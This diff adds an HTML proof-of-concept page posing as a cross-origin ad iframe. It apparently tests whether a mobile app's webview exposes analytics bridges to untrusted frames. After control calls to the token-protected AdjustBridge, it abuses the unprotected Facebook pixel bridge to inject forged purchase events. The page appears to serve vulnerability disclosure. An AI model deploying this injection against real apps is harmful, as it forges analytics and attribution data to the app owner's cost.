@@ -1,0 +1,24 @@
+<!doctype html><html><body style="font-family:sans-serif"><h4>Third-party ad (origin http://10.0.2.2:8001)</h4><pre id="l"></pre>
+<script>
+function log(m){ document.getElementById('l').textContent += m + '\n'; console.log('[ATTACKER-IFRAME] ' + m); }
+log('location.origin=' + location.origin + ' top-is-same-origin=' + (function(){try{return !!top.document;}catch(e){return false;}})());
+var fb = window['fbmq_308873563017393'];
+log('typeof AdjustBridge=' + typeof window.AdjustBridge + ' typeof fbmq_=' + typeof fb);
+
+setTimeout(function(){ // give the app page time to finish Adjust.initSdk (async, waits for its bridge token)
+// Negative control: the token-gated main bridge object, called from this iframe without the token.
+var ev = {eventToken:'a4fd35', revenue:null, currency:null, callbackParameters:[],
+          partnerParameters:['injected_by','CONTROL-main-bridge'], deduplicationId:null, callbackId:null};
+try { AdjustBridge.trackEvent(JSON.stringify(ev)); log('control: AdjustBridge.trackEvent called (no token)'); } catch(e) { log('control error ' + e); }
+try { AdjustBridge.trackEvent(JSON.stringify(ev), 'guessed-token'); log('control: AdjustBridge.trackEvent called (wrong token)'); } catch(e) { log('control error ' + e); }
+
+// Bypass: the Facebook pixel interface has no token check and is exposed to every frame.
+for (var i = 1; i <= 3; i++) {
+  fb.sendEvent('attacker-pixel', 'fb_mobile_purchase',
+               JSON.stringify({injected_by: 'cross-origin-iframe', fake_order_id: 'FAKE-' + i}));
+  log('bypass: fbmq_.sendEvent #' + i + ' sent');
+}
+fb.sendEvent('attacker-pixel', 'any_unmapped_name', JSON.stringify({injected_by: 'cross-origin-iframe', note: 'falls back to default token'}));
+log('bypass: unmapped event sent (default token fallback)');
+}, 5000);
+</script></body></html>
